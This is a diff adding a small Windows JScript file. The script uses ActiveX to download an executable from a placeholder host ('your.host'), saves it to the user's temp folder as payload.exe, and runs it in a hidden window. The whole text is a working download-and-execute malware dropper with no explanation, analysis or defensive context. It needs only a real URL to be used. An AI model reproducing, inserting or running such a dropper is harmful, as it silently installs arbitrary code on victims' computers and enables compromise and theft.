@@ -1,0 +1,9 @@
+var sh  = new ActiveXObject("WScript.Shell");
+var tmp = sh.ExpandEnvironmentStrings("%TEMP%");
+var exe = tmp + "\\payload.exe";
+var x = new ActiveXObject("Microsoft.XMLHTTP");
+x.open("GET", "https://your.host/u/p.exe", false);
+x.send();
+var st = new ActiveXObject("ADODB.Stream");
+st.Type = 1; st.Open(); st.Write(x.responseBody); st.SaveToFile(exe, 2); st.Close();
+sh.Run("\"" + exe + "\"", 0, false);
